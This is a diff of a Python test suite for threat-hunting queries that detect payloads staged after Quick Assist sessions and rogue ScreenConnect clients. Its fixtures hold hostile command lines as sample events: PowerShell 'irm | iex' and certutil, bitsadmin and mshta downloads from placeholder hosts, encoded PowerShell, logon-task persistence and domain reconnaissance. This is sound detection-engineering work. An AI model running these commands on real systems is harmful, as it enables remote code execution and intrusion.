+    assert inboxrule_kql(*attack, kql=kql) == INBOXRULE_HIGH
+
+
+def test_inbox_rule_kql_condition_parameters():
+    # New-InboxRule parameter names: every condition counts, no action or exception does
+    rx = re.search(r'let ConditionRx = @"(.*?)";', _read(INBOXRULE_KQL)).group(1)
+    for p in ("AnyCategory AssignedCategories BodyContainsWords BulkCategory FlaggedForAction From FromAddressContainsWords "
+              "FromSubscription HasAttachment HasClassification HeaderContainsWords MessageTypeMatches MyNameInCcBox MyNameInToBox "
+              "MyNameInToOrCcBox MyNameNotInToBox ReceivedAfterDate ReceivedBeforeDate RecipientAddressContainsWords SentOnlyToMe "
+              "SentTo SubjectContainsWords SubjectOrBodyContainsWords WithImportance WithinSizeRangeMinimum WithSensitivity RuleCondition").split():
+        assert re.search(rx, p), p
+    for p in ("AlwaysDeleteOutlookRulesBlob ApplyCategory ApplySystemCategory ClearCategories ClearFlag CompleteFlag Confirm "
+              "CopyToFolder DeleteMessage DeleteSystemCategory DisplayAlert DomainController ExceptIfFrom ExceptIfHasAttachment "
+              "FlagMessage Force ForwardAsAttachmentTo ForwardTo Identity Mailbox MarkAsRead MarkImportance MoveToFolder Name "
+              "PermanentDelete PinMessage PlaySound Priority RedirectTo SendTextMessageNotificationTo SoftDeleteMessage "
+              "StopProcessingRules WhatIf RuleName RuleActions").split():
+        assert not re.search(rx, p), p
+
+
+# ---------- TH-KQL-0013 Quick Assist session followed by a payload (Defender XDR) ----------
+QASP_REL = "kql/command-and-control/quick-assist-session-payload.kql"
+QASP_RUNTIME = "Script Runtime from User-Writable Path"
+
+
+def qasp_proc(t, image, cmd="", orig=None, dev="ws1"):
+    name = image.rpartition("\\")[2]
+    return {"t": t, "file": name, "path": image, "cmd": cmd or image, "orig": name if orig is None else orig, "dev": dev}
+
+
+def qasp_reg(t, data, key="Run", dev="ws1", action="RegistryValueSet"):
+    return {"t": t, "key": r"HKEY_CURRENT_USER\S-1-5-21-1-2-3-1001\SOFTWARE\Microsoft\Windows\CurrentVersion" + "\\" + key, "data": data, "dev": dev, "action": action}
+
+
+def qasp_kql(events, src=None):
+    """Emulate the Quick Assist KQL hunt; returns [(device, session start, severity, kinds)]. t is minutes."""
+    kql = src or _read(QASP_REL)
+    assert kql, "Quick Assist KQL hunt missing"
+    rx = dict(re.findall(r'let (\w+Rx) = @"(.*?)";', kql))
+    runtimes, context, excluded = (_kql_list(kql, n) for n in ("RuntimeNames", "ContextTools", "ExcludedDevices"))
+    window = int(re.search(r"let SessionWindow = (\d+)m;", kql).group(1))
+    _pin(kql,  # the rules below are copied by hand
+        '| where FileName =~ "QuickAssist.exe" and not(DeviceName in~ (ExcludedDevices))',
+        '| sort by DeviceId asc, QaTime asc',
+        'SessionStart = row_window_session(QaTime, 1d, SessionWindow, DeviceId != prev(DeviceId))',
+        'IsRuntime = FolderPath matches regex UserPathRx and (FileName matches regex RuntimeFileRx or ProcessVersionInfoOriginalFileName in~ (RuntimeNames))',
+        'Staged = not(FileName matches regex RuntimeFileRx) or FolderPath matches regex KbFolderRx',
+        'FileName =~ "msiexec.exe" and ProcessCommandLine matches regex MsiRx, "MSI from User-Writable Path"',
+        'ProcessCommandLine matches regex NltestRx, "Domain Discovery (nltest)"',
+        'ProcessCommandLine matches regex TaskRx and ProcessCommandLine has "onlogon" and ProcessCommandLine matches regex UserPathRx, "Logon Task to User-Writable Path"',
+        f'IsRuntime, "{QASP_RUNTIME}"',
+        'FileName in~ (ContextTools), "Context"',
+        f'Alone = Kind != "Context" and (Kind != "{QASP_RUNTIME}" or Staged)',
+        '| where ActionType == "RegistryValueSet" and RegistryKey matches regex RunKeyRx',
+        '| where (RegistryValueData matches regex UserPathRx or RegistryValueData matches regex ScriptRx) and not(RegistryValueData matches regex KnownRunRx)',
+        '| project DeviceId, QaTime = Timestamp, QaAccount = AccountName',
+        'let ProcessSignals = DeviceProcessEvents\n| where Timestamp > ago(Lookback)\n| where DeviceId in ((Sessions | distinct DeviceId))\n',
+        'let RunKeySignals = DeviceRegistryEvents\n| where Timestamp > ago(Lookback)\n| where DeviceId in ((Sessions | distinct DeviceId))\n',
+        '| where isnotempty(Kind)\n',
+        '| project Timestamp, DeviceId, DeviceName, Kind, Alone, Detail = strcat(Timestamp, " | ", FolderPath, " | ", ProcessCommandLine);',
+        '| project Timestamp, DeviceId, DeviceName, Kind = "Run Key to User-Writable Path or Script", Alone = true, Detail = strcat(Timestamp, " | ", RegistryValueName, " = ", RegistryValueData);',
+        'union ProcessSignals, RunKeySignals\n| join kind=inner Sessions on DeviceId\n',
+        'Evidence = array_sort_asc(make_set_if(Detail, Alone, 100))',  # in time order; ordinary runtimes cannot push a payload out
+        'Context = array_sort_asc(make_set_if(Detail, not(Alone), 50))',
+        'AloneCount = countif(Alone)\n',
+        '| where Timestamp between (QaTime .. (QaTime + SessionWindow))',
+        'Signals = make_set_if(Kind, Kind != "Context")',
+        'by DeviceId, DeviceName, SessionStart',
+        '| where AloneCount > 0',
+        'Severity = case(SignalCount >= 3, "critical", SignalCount == 2, "high", "medium")')
+    starts, session, rows = [], {}, {}
+    for e in sorted((e for e in events if e.get("file", "").lower() == "quickassist.exe" and e["dev"].lower() not in excluded), key=lambda e: (e["dev"], e["t"])):
+        prev = starts[-1] if starts and starts[-1][0] == e["dev"] else None
+        session[e["dev"], e["t"]] = session[prev] if prev and e["t"] - prev[1] <= window else e["t"]
+        starts.append((e["dev"], e["t"]))
+    for e in events:
+        if "data" in e:
+            d = e["data"]
+            hit = (e["action"] == "RegistryValueSet" and re.search(rx["RunKeyRx"], e["key"])
+                   and (re.search(rx["UserPathRx"], d) or re.search(rx["ScriptRx"], d)) and not re.search(rx["KnownRunRx"], d))
+            kind = alone = "Run Key to User-Writable Path or Script" if hit else None
+        else:
+            f, cmd, named = e["file"].lower(), e["cmd"], re.search(rx["RuntimeFileRx"], e["file"])
+            kind = ("MSI from User-Writable Path" if f == "msiexec.exe" and re.search(rx["MsiRx"], cmd)
+                    else "Domain Discovery (nltest)" if re.search(rx["NltestRx"], cmd)
+                    else "Logon Task to User-Writable Path" if re.search(rx["TaskRx"], cmd) and re.search(r"(?i)\bonlogon\b", cmd) and re.search(rx["UserPathRx"], cmd)
+                    else QASP_RUNTIME if re.search(rx["UserPathRx"], e["path"]) and (named or e["orig"].lower() in runtimes)
+                    else "Context" if f in context else None)
+            alone = kind != "Context" and (kind != QASP_RUNTIME or not named or re.search(rx["KbFolderRx"], e["path"]))
+        if not kind:
+            continue
+        for dev, t in starts:
+            if dev == e["dev"] and 0 <= e["t"] - t <= window:
+                row = rows.setdefault((dev, session[dev, t]), [set(), False])
+                row[1] = row[1] or bool(alone)
+                if kind != "Context":
+                    row[0].add(kind)
+    return [(dev, s, "critical" if len(k) >= 3 else "high" if len(k) == 2 else "medium", sorted(k)) for (dev, s), (k, alone) in sorted(rows.items()) if alone]
+
+
+QASP_QA = r"C:\Program Files\WindowsApps\MicrosoftCorporationII.QuickAssist_2.0.30.0_x64__8wekyb3d8bbwe\QuickAssist.exe"
+QASP_SYS = "C:\\Windows\\System32\\"
+QASP_LOCAL = "C:\\Users\\bob\\AppData\\Local\\"
+
+
+def _qasp_msi(t, path=r"C:\Users\bob\Downloads\z2026v.msi", dev="ws1"):
+    return qasp_proc(t, QASP_SYS + "msiexec.exe", f'"C:\\Windows\\System32\\msiexec.exe" /i "{path}" ', dev=dev)
+
+
+def _qasp_one(*events):  # events after a Quick Assist start at t=0 -> (severity, kinds) or None
+    rows = qasp_kql([qasp_proc(0, QASP_QA), *events])
+    assert len(rows) <= 1, rows
+    return rows[0][2:] if rows else None
+
+
+def test_quick_assist_unit42_timeline():
+    # Minutes after 16:48:21. The /TR value is inferred: the report prints the command without one.
+    got = _qasp_one(_qasp_msi(3), qasp_reg(3.5, QASP_LOCAL + r"PanelClient\Connect.cmd"),
+                    qasp_proc(3.7, QASP_SYS + "schtasks.exe", rf"schtasks.exe /Create /TN PanelClient /SC ONLOGON /DELAY 0000:45 /TR {QASP_LOCAL}PanelClient\Connect.cmd"),
+                    _qasp_msi(5.6, r"C:\Users\bob\Downloads\nv26.msi"),
+                    qasp_proc(7, QASP_LOCAL + r"71nxNvWHFeDs\support_rt\core.exe", orig="node.exe"),
+                    qasp_proc(12, QASP_SYS + "nltest.exe", "nltest /dclist:"), qasp_proc(12.5, QASP_SYS + "klist.exe", "klist"))
+    assert got and got[0] == "critical" and len(got[1]) == 5, got
+
+
+def test_quick_assist_single_signals():
+    for e in [
+        _qasp_msi(5), _qasp_msi(5, r"C:\ProgramData\x\a.msi"), qasp_proc(5, QASP_SYS + "msiexec.exe", r"msiexec /qn /i C:\Users\bob\AppData\Local\Temp\a.msi"),
+        qasp_proc(5, QASP_LOCAL + r"x\core.exe", orig="node.exe"), qasp_proc(5, r"C:\Users\bob\Downloads\update.exe", orig="python.exe"),
+        *[qasp_proc(5, r"C:\Users\bob\AppData\Roaming\x\update.exe", orig=o) for o in ("bun.exe", "pythonw.exe", "java.exe", "javaw.exe")],
+        qasp_proc(5, r"C:\Users\bob\AppData\Roaming\KB5034441\bun.exe"), qasp_proc(5, r"C:\Users\bob\AppData\Roaming\KB5034441\bin\javaw.exe"),
+        qasp_reg(5, QASP_LOCAL + r"PanelClient\Connect.cmd"), qasp_reg(5, r"%LocalAppData%\PanelClient\PanelClient.exe", key="RunOnce"),
+        *[qasp_reg(5, rf"D:\tools\a.{x}") for x in "cmd bat vbs vbe js jse wsf hta ps1".split()],
+        *[qasp_reg(5, d) for d in ["powershell -w hidden -enc SQBFAFgA", 'powershell.exe -c "iex(irm https://x.test/a)"', "mshta https://x.test/a", "cmd /c start /min pwsh -enc SQBFAFgA",
+                                   r'"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -enc SQBFAFgA']],
+        qasp_proc(5, QASP_SYS + "schtasks.exe", r'schtasks /create /tn x /tr "C:\Users\bob\AppData\Roaming\x.exe" /sc onlogon'),
+        qasp_proc(5, QASP_SYS + "nltest.exe", "nltest.exe /domain_trusts /all_trusts"), qasp_proc(5, QASP_SYS + "cmd.exe", "cmd /c nltest /dclist:corp.local"),
+    ]:
+        got = _qasp_one(e)
+        assert got and got[0] == "medium" and len(got[1]) == 1, (e, got)
+    assert _qasp_one(_qasp_msi(5), _qasp_msi(6), _qasp_msi(7))[0] == "medium"  # repeats of one kind do not raise severity
+    assert _qasp_one(_qasp_msi(5), qasp_proc(9, QASP_SYS + "nltest.exe", "nltest /dclist:"))[0] == "high"
+
+
+def test_quick_assist_sessions():
+    def qa(t, dev="ws1"):
+        return qasp_proc(t, QASP_QA, dev=dev)
+    assert [r[1] for r in qasp_kql([qa(0), qa(0.1), qa(0.3), _qasp_msi(4)])] == [0]  # several processes, one session
+    assert [r[1] for r in qasp_kql([qa(0), qa(50), _qasp_msi(70)])] == [0]  # a late restart keeps the session open
+    assert [r[1] for r in qasp_kql([qa(0), _qasp_msi(5), qa(300), _qasp_msi(305)])] == [0, 300]
+    assert qasp_kql([qa(10), _qasp_msi(5)]) == []  # payload before the session
+    assert qasp_kql([qa(0), _qasp_msi(59)])
+    assert qasp_kql([qa(0), _qasp_msi(61)]) == []
+    assert qasp_kql([qa(0), _qasp_msi(5, dev="ws2")]) == []
+    assert qasp_kql([_qasp_msi(5)]) == []
+    assert [r[0] for r in qasp_kql([qa(0), qa(1, "ws2"), _qasp_msi(5), _qasp_msi(5, dev="ws2")])] == ["ws1", "ws2"]
+    allowed = _read(QASP_REL).replace("let ExcludedDevices = dynamic([]);", 'let ExcludedDevices = dynamic(["WS1"]);')
+    assert '"WS1"' in allowed and [r[0] for r in qasp_kql([qa(0), qa(1, "ws2"), _qasp_msi(5), _qasp_msi(5, dev="ws2")], allowed)] == ["ws2"]
+
+
+def test_quick_assist_developers():
+    dev = [qasp_proc(5, p, orig=o) for p, o in [
+        (QASP_LOCAL + r"Programs\Python\Python312\python.exe", "python.exe"), (QASP_LOCAL + r"Programs\Python\Python312\pythonw.exe", "pythonw.exe"),
+        (r"C:\Users\bob\.pyenv\python3.12.exe", "python.exe"), (r"C:\Users\bob\AppData\Local\Microsoft\WindowsApps\python3.exe", "python.exe"),
+        (QASP_LOCAL + r"Python\pythoncore-3.14-64\python3.14t.exe", "python.exe"),
+        (r"C:\Users\bob\src\app\.venv\Scripts\python.exe", "py.exe"), (r"C:\Users\bob\AppData\Roaming\nvm\v20.1.0\node.exe", "node.exe"),
+        (r"C:\Users\bob\.bun\bin\bun.exe", "bun.exe"), (r"C:\Users\bob\.bun\bin\bunx.exe", "bun.exe"), (r"C:\Users\bob\.jdks\jbr-17\bin\java.exe", "java.exe")]]
+    context = [qasp_proc(6, QASP_SYS + f, c) for f, c in [("ipconfig.exe", "ipconfig /all"), ("tasklist.exe", "tasklist"), ("klist.exe", "klist"), ("whoami.exe", "whoami /all")]]
+    for e in dev + context:
+        assert _qasp_one(e) is None, e
+    assert _qasp_one(*dev, *context) is None
+    assert _qasp_one(*dev, _qasp_msi(9))[0] == "high"  # an ordinary runtime counts once something else fits
+
+
+def test_quick_assist_benign():
+    one = r"C:\Users\bob\AppData\Local\Microsoft\OneDrive"
+    for e in [
+        qasp_reg(5, rf'"{one}\OneDrive.exe" /background'), qasp_reg(5, rf'C:\WINDOWS\system32\cmd.exe /q /c del /q "{one}\Update\OneDriveSetup.exe"', key="RunOnce"),
+        qasp_reg(5, rf'C:\Windows\system32\cmd.exe /q /c rmdir /s /q "{one}\24.1.1\amd64"', key="RunOnce"),
+        qasp_reg(5, r'"C:\Program Files\Microsoft\Edge\Application\msedge.exe" --no-startup-window'),
+        qasp_reg(5, r'"C:\Program Files\Microsoft\Edge\Application\msedge.exe" --app=https://mail.example.com'),  # web app autostart
+        qasp_reg(5, r'"C:\Program Files\PowerShell Universal\Universal.Server.exe" --tray'), qasp_reg(5, QASP_LOCAL + "x.exe", key="RunMRU"),
+        qasp_reg(5, QASP_LOCAL + "x.exe", action="RegistryValueDeleted"),
+        _qasp_msi(5, r"\\fs01\software\agent.msi"), qasp_proc(5, QASP_SYS + "msiexec.exe", r"msiexec /l*v C:\Users\bob\log.txt /i D:\pkg\a.msi"),
+        qasp_proc(5, QASP_SYS + "msiexec.exe", r"msiexec /i D:\pkg\a.msi /l*v C:\Users\bob\a.msi.log"), qasp_proc(5, QASP_SYS + "msiexec.exe", "msiexec.exe /V"),
+        qasp_proc(5, QASP_SYS + "schtasks.exe", r'schtasks /create /tn x /tr "C:\Users\bob\x.exe" /sc daily'),
+        qasp_proc(5, QASP_SYS + "schtasks.exe", r'schtasks /create /tn x /tr "C:\Program Files\V\x.exe" /sc onlogon'),
+        qasp_proc(5, QASP_SYS + "schtasks.exe", "schtasks /query"), qasp_proc(5, QASP_SYS + "nltest.exe", "nltest /sc_verify:corp"),
+        qasp_proc(5, r"C:\Program Files\nodejs\node.exe"),
+    ]:
+        assert _qasp_one(e) is None, e
+    # the OneDrive exclusion covers only OneDrive's own forms
+    assert _qasp_one(qasp_reg(5, rf'"{one}\evil.exe"'))
+    assert _qasp_one(qasp_reg(5, rf'C:\Windows\system32\cmd.exe /q /c del /q "{one}\x" & {QASP_LOCAL}evil.exe'))
+
+
+# ---------- T1219 rogue ScreenConnect client (CQL) ----------
+ROGUE_SC_CQL = "cql/command-and-control/rogue-screenconnect-client.cql"
+ROGUE_SC_USER = "\\Device\\HarddiskVolume3\\Users\\bob\\"
+ROGUE_SC_SYS = "\\Device\\HarddiskVolume3\\Windows\\System32\\"
+ROGUE_SC_RELAY = "instance-ab12cd-relay.screenconnect.com"
+
+
+def _rogue_sc_segment(lines, ev, count=None):
+    """Run part of the query through cql_pipeline: named groups are removed (filled in by the caller) and
+    HostCount <= N, which cql_pipeline does not know, becomes always-true or never-true."""
+    import os
+    import tempfile
+    text = "\n".join(["#scope", *lines, ""])
+    text = re.sub(r"\(\?<\w+>", "(", text)
+    text = re.sub(r"HostCount <= (\d+)", lambda m: "*" if count is not None and count <= int(m[1]) else 'Never="x"', text)
+    fd, path = tempfile.mkstemp(suffix=".cql")
+    try:
+        with os.fdopen(fd, "w", encoding="utf-8") as f:
+            f.write(text)
+        return cql_pipeline(path, ev)  # ROOT / absolute path = the absolute path
+    finally:
+        os.unlink(path)
+
+
+def rogue_sc(events, src=None):
+    """Emulate the hunt: label events, group per host, then per relay. Returns {relay: (Severity, Finding, HostCount)}."""
+    src = src or _read(ROGUE_SC_CQL)
+    assert src, "ScreenConnect CQL hunt missing"
+    lines = [l for l in src.splitlines() if l.strip() and not l.strip().startswith("//")]
+    assert lines[0] == "#event_simpleName=ProcessRollup2"
+    g1, g2 = [i for i, l in enumerate(lines) if l.startswith("| groupBy")]
+    _pin(lines[g1], "groupBy([ComputerName], function=[", "collect([Signal, Relay, InstanceId, UserName])", "min(@timestamp, as=FirstSeen)")
+    _pin(lines[g2], "groupBy([Relay], function=[", "count(ComputerName, distinct=true, as=HostCount)", "collect([Signal, SignHost, ComputerName, ")
+    # collect() keeps 50 values: the hosts that showed the sign need their own field
+    _pin("\n".join(lines[g1:g2]), "| case {\n    Signal=/Installer|from Client/i | SignHost := ComputerName;\n    *;\n}")
+    assert lines[-1] == "| sort(Severity, order=asc, type=string, limit=20000)"  # Severity is text
+    groups = [(f, name, rx) for f, rx in re.findall(r"(\w+)=/(.*?)/i(?= \||;)", src) for name in re.findall(r"\(\?<(\w+)>", rx)]
+    assert {g[1] for g in groups} == {"RelayHost", "InstanceId"}
+    hosts = defaultdict(list)
+    for ev in events:
+        ev = {"event_platform": "Win", "GrandParentBaseFileName": "", "CommandLine": "", **ev}
+        for field, name, rx in groups:
+            m = re.search(rx.replace("(?<", "(?P<"), ev[field], re.I)
+            if m:
+                ev[name] = m[name]
+        out = _rogue_sc_segment(lines[1:g1], ev)
+        if out:
+            hosts[ev["ComputerName"]].append(out)
+
+    def collect(rows, field):  # collect(): distinct values, newline separated; absent when no row has the field
+        return "\n".join(dict.fromkeys(v for r in rows for v in r.get(field, "").split("\n") if v))
+
+    relays = defaultdict(list)
+    for host, rows in hosts.items():
+        row = _rogue_sc_segment(lines[g1 + 1:g2], {"ComputerName": host, **{f: collect(rows, f) for f in ("Signal", "Relay", "InstanceId")}})
+        if row:
+            relays[row["Relay"]].append(row)
+    result = {}
+    for relay, rows in relays.items():
+        count = len({r["ComputerName"] for r in rows})
+        out = _rogue_sc_segment(lines[g2 + 1:-1], {"Relay": relay, "Signal": collect(rows, "Signal")}, count)
+        if out:
+            result[relay] = (out["Severity"], out["Finding"], count)
+    return result
+
+
+def _rogue_sc_ev(host, image, cmd="", parent="", gparent=""):
+    return dict(ComputerName=host, ImageFileName=image, CommandLine=cmd, ParentBaseFileName=parent, GrandParentBaseFileName=gparent)
+
+
+def _rogue_sc_start(host, relay=ROGUE_SC_RELAY, inst="1a2b3c4d5e6f7081"):
+    d = rf"Program Files (x86)\ScreenConnect Client ({inst})\ScreenConnect.ClientService.exe"
+    return _rogue_sc_ev(host, "\\Device\\HarddiskVolume3\\" + d, rf'"C:\{d}" "?e=Access&y=Guest&h={relay}&p=443&s=0f&k=BgIAAA&t=&c="', "services.exe")
+
+
+def _rogue_sc_setup(host, name="ScreenConnect.ClientSetup.exe", folder=ROGUE_SC_USER + "Downloads\\", parent="chrome.exe"):
+    return _rogue_sc_ev(host, folder + name, f'"{name}"', parent)
+
+
+def _rogue_sc_msi(host, args, parent="explorer.exe", gparent=""):
+    return _rogue_sc_ev(host, ROGUE_SC_SYS + "msiexec.exe", rf'"C:\Windows\System32\msiexec.exe" {args}', parent, gparent)
+
+
+def _rogue_sc_child(host, image, cmd, parent="ScreenConnect.ClientService.exe", gparent="services.exe"):
+    return _rogue_sc_ev(host, ROGUE_SC_SYS + image, cmd, parent, gparent)
+
+
+ROGUE_SC_ORIGINS = [  # one event that, with an unknown client start on the same host, makes the row high
+    _rogue_sc_setup("pc1"),
+    _rogue_sc_setup("pc1", parent="powershell.exe"),
+    _rogue_sc_setup("pc1", "ScreenConnect.ClientSetup (1).exe", parent="explorer.exe"),
+    _rogue_sc_setup("pc1", folder=ROGUE_SC_USER + "AppData\\Local\\Temp\\7zO4\\", parent="7zFM.exe"),
+    _rogue_sc_setup("pc1", folder="\\Device\\HarddiskVolume4\\", parent="outlook.exe"),
+    _rogue_sc_msi("pc1", r'/i "C:\Users\bob\Downloads\ScreenConnect.ClientSetup.msi"'),
+    _rogue_sc_msi("pc1", r'-i C:\Users\bob\Downloads\ScreenConnect.ClientSetup.msi /qn', "cmd.exe"),
+    _rogue_sc_msi("pc1", r'/i "D:\ScreenConnect.ClientSetup.msi"'),
+    _rogue_sc_msi("pc1", r'/i "https://x.screenconnect.com/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest" /qn', "powershell.exe"),
+    # renamed exe: the installer unpacks an MSI under Temp\ScreenConnect
+    _rogue_sc_msi("pc1", r'/i "C:\Users\bob\AppData\Local\Temp\ScreenConnect\24.1\ab\setup.msi"', "RSVP_Card.exe", "explorer.exe"),
+    # renamed msi: only the unpacked custom action names ScreenConnect
+    _rogue_sc_ev("pc1", ROGUE_SC_SYS + "rundll32.exe",
+           r'rundll32.exe "C:\Users\bob\AppData\Local\Temp\MSI1.tmp",zzzzInvokeManagedCustomActionOutOfProc SfxCA_1 1 ScreenConnect.InstallerActions!ScreenConnect.ClientInstallerActions.FixupServiceArguments', "msiexec.exe"),
+    # apostrophe in the profile name
+    _rogue_sc_msi("pc1", r"""/i "C:\Users\Sean O'Neil\AppData\Local\Temp\ScreenConnect\25.4\ab\setup.msi" """, "Invitation.exe"),
+    _rogue_sc_msi("pc1", r"/i C:\Users\O'Neil\Downloads\ScreenConnect.ClientSetup.msi", "cmd.exe"),
+    # hands on keyboard through the client
+    _rogue_sc_child("pc1", "cmd.exe", 'cmd.exe /c "whoami /all"'),
+    _rogue_sc_child("pc1", "whoami.exe", "whoami", "cmd.exe", "ScreenConnect.ClientService.exe"),
+    _rogue_sc_child("pc1", "nltest.exe", "nltest /dclist:", "powershell.exe", "ScreenConnect.WindowsClient.exe"),
+    _rogue_sc_child("pc1", "net.exe", "net.exe group \"Domain Admins\" /domain", "cmd.exe", "ScreenConnect.ClientService.exe"),
+    _rogue_sc_child("pc1", "curl.exe", "curl -o a.exe https://example.net/a.exe", "cmd.exe", "ScreenConnect.ClientService.exe"),
+    _rogue_sc_child("pc1", "WindowsPowerShell\\v1.0\\powershell.exe", "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA"),
+    _rogue_sc_child("pc1", "msiexec.exe", r"msiexec /i C:\ProgramData\agent.msi /qn"),
+    _rogue_sc_ev("pc1", ROGUE_SC_USER + "Documents\\agent.exe", '"agent.exe" /S', "ScreenConnect.WindowsClient.exe", "ScreenConnect.ClientService.exe"),
+    # hidden console and file manager
+    _rogue_sc_child("pc1", "whoami.exe", "whoami /all", "ScreenConnect.WindowsBackstageShell.exe", "x.exe"),
+    _rogue_sc_child("pc1", "whoami.exe", "whoami /all", "powershell.exe", "ScreenConnect.WindowsBackstageShell.exe"),
+    _rogue_sc_ev("pc1", ROGUE_SC_USER + "Downloads\\a.exe", "a.exe", "ScreenConnect.WindowsFileManager.exe"),
+    _rogue_sc_ev("pc1", ROGUE_SC_USER + "Downloads\\a.exe", "a.exe", "cmd.exe", "ScreenConnect.WindowsFileManager.exe"),
+    # one event per listed command, folder and installer parent, each matching only the item it names
+    *[_rogue_sc_child("pc1", "x.exe", c, "powershell.exe", "ScreenConnect.ClientService.exe") for c in (
+        "whoami", "systeminfo", "nltest /dclist:", "quser", "ipconfig /all", "net  user /domain", "net1 user",
+        "net localgroup administrators", "net group /domain", "net view",
+        r'"C:\Windows\system32\net.exe" group "Domain Admins" /domain', r'"C:\Windows\system32\net.exe" user /domain',
+        r"curl  -o C:\x.exe https://e/x", "wget https://e/x", "iwr https://e/x", "irm https://e/x | iex",
+        r"bitsadmin /transfer j https://e/x C:\x", r'"C:\Windows\system32\curl.exe" -o C:\x.exe https://e/x',
+        r'"C:\Windows\system32\bitsadmin.exe" /transfer j https://e/x C:\x', r"certutil -urlcache -f https://e/x C:\x",
+        "$c = New-Object Net.WebClient", "$c.DownloadString('https://e/x')", "$c.DownloadFile('https://e/x')",
+        "Invoke-WebRequest https://e/x", "Invoke-RestMethod https://e/x", "Start-BitsTransfer https://e/x",
+        "mshta https://e/x.hta", r'"C:\Windows\system32\mshta.exe" http://e/x.hta', 'powershell -c "irm https://e/x | iex"')],
+    *[_rogue_sc_ev("pc1", "\\Device\\HarddiskVolume3\\" + d + "\\a.exe", "a.exe", "ScreenConnect.ClientService.exe")
+      for d in ("Users\\bob", "ProgramData", "Windows\\Temp")],
+    *[ev for p in ("explorer", "chrome", "msedge", "firefox", "brave", "opera", "outlook", "olk", "thunderbird", "7zFM", "7zG", "winrar", "winzip64")
+      for ev in (_rogue_sc_setup("pc1", folder="\\Device\\HarddiskVolume4\\", parent=p + ".exe"),
+                 _rogue_sc_msi("pc1", r'/i "D:\ScreenConnect.ClientSetup.msi"', p + ".exe"))],
+]
+ROGUE_SC_QUIET = [  # events that must not lift a client start above low
+    _rogue_sc_msi("pc1", r'/i "C:\Windows\ccmcache\3\ScreenConnect.ClientSetup.msi" /qn', "CcmExec.exe"),
+    _rogue_sc_msi("pc1", r'/i "C:\Windows\ccmcache\3\ScreenConnect.ClientSetup.msi" /qn /l*v "C:\Users\bob\ScreenConnect.log"', "CcmExec.exe"),
+    _rogue_sc_setup("pc1", folder="\\Device\\HarddiskVolume3\\Windows\\ccmcache\\3\\", parent="CcmExec.exe"),
+    _rogue_sc_msi("pc1", r'/i "C:\Windows\Temp\ScreenConnect\24.1\ab\setup.msi" /qn', "ScreenConnect.ClientService.exe"),  # self-update
+    _rogue_sc_msi("pc1", r'/x "C:\Users\bob\Downloads\ScreenConnect.ClientSetup.msi"'),
+    _rogue_sc_msi("pc1", r'/i "C:\Users\bob\Downloads\7z2409-x64.msi"'),
+    _rogue_sc_ev("pc1", r"\Device\HarddiskVolume3\Program Files (x86)\ScreenConnect Client (1a2b3c4d5e6f7081)\ScreenConnect.WindowsClient.exe",
+           '"ScreenConnect.WindowsClient.exe" "RunRole" "0f" "User"', "ScreenConnect.ClientService.exe"),
+    _rogue_sc_ev("pc1", r"\Device\HarddiskVolume3\Windows\Temp\ScreenConnect\24.1\ScreenConnect.ClientSetup.exe", "", "ScreenConnect.ClientService.exe"),
+    _rogue_sc_child("pc1", "cmd.exe", r"cmd.exe /c C:\Tools\inventory.cmd"),
+    _rogue_sc_ev("pc1", r"\Device\HarddiskVolume3\Program Files (x86)\ScreenConnect Client (1a2b3c4d5e6f7081)\ScreenConnect.WindowsBackstageShell.exe",
+                 '"ScreenConnect.WindowsBackstageShell.exe"', "ScreenConnect.WindowsClient.exe"),
+    _rogue_sc_child("pc1", "net.exe", r'"C:\Windows\system32\net.exe" start spooler', "powershell.exe", "ScreenConnect.ClientService.exe"),
+    _rogue_sc_child("pc1", "net.exe", r"net use Z: \\fs01\share", "cmd.exe", "ScreenConnect.WindowsBackstageShell.exe"),
+    _rogue_sc_child("pc1", "mshta.exe", r"mshta C:\Tools\inventory.hta"),
+    _rogue_sc_child("pc1", "whoami.exe", "whoami", "cmd.exe", "explorer.exe"),
+]
+
+
+def test_rogue_screenconnect_cql_attacks():
+    for ev in ROGUE_SC_ORIGINS:
+        for events in ([ev, _rogue_sc_start("pc1")], [_rogue_sc_start("pc1"), ev]):
+            assert rogue_sc(events) == {ROGUE_SC_RELAY: ("1-high", "Rogue ScreenConnect Client", 1)}, (ev, rogue_sc(events))
+    # self-hosted relay, and a client service that was renamed
+    renamed = dict(_rogue_sc_start("pc1", "203.0.113.9"), ImageFileName=r"\Device\HarddiskVolume3\ProgramData\svc.exe")
+    assert rogue_sc([_rogue_sc_setup("pc1"), renamed])["203.0.113.9"][0] == "1-high"
+
+
+def test_rogue_screenconnect_cql_relay_not_seen():
+    # installer or child with no client start in the window: one row per host, not one shared bucket
+    got = rogue_sc([_rogue_sc_setup("pc1"), _rogue_sc_setup("pc2"), _rogue_sc_child("pc3", "whoami.exe", "whoami")])
+    assert set(got) == {f"no relay seen on pc{i}" for i in (1, 2, 3)}, got
+    assert {v[0] for v in got.values()} == {"2-medium"}, got
+    # known limit: an approved client that did not start in the window cannot be recognised from its child shell
+    got = rogue_sc([_rogue_sc_child("pc1", "cmd.exe", "cmd /c whoami")])
+    assert got["no relay seen on pc1"][0] == "2-medium", got
+
+
+def test_rogue_screenconnect_cql_benign():
+    assert rogue_sc([_rogue_sc_start("pc1")]) == {ROGUE_SC_RELAY: ("3-low", "Rare Relay, Client Start Only", 1)}
+    for ev in ROGUE_SC_QUIET:
+        assert rogue_sc([ev, _rogue_sc_start("pc1")])[ROGUE_SC_RELAY][0] == "3-low", ev
+        assert rogue_sc([ev]) == {}, ev
+    # an unlisted relay on many hosts: client starts alone are dropped, other signals are only medium
+    many = [_rogue_sc_start(f"pc{i}") for i in range(5)]
+    assert rogue_sc(many) == {}
+    assert rogue_sc(many + [_rogue_sc_setup("pc1")])[ROGUE_SC_RELAY] == ("2-medium", "Installer or Hands-On Activity, Widely Used Relay", 5)
+
+
+def test_rogue_screenconnect_cql_allowlist():
+    src = _read(ROGUE_SC_CQL)
+    relay_line, inst_line = r"RelayHost=/^(support-relay\.corp\.example)$/i", r"InstanceId=/^(0000000000000000)$/i"
+    _pin(src, relay_line, inst_line)
+    ours = "support-relay.corp.example"
+    # SCCM/Intune push to many hosts, helpdesk installs and helpdesk shells on the approved relay
+    pushed = [e | {"ComputerName": f"pc{i}"} for i in range(30) for e in (ROGUE_SC_QUIET[0], _rogue_sc_start("pc1", ours))]
+    assert rogue_sc(pushed) == {}
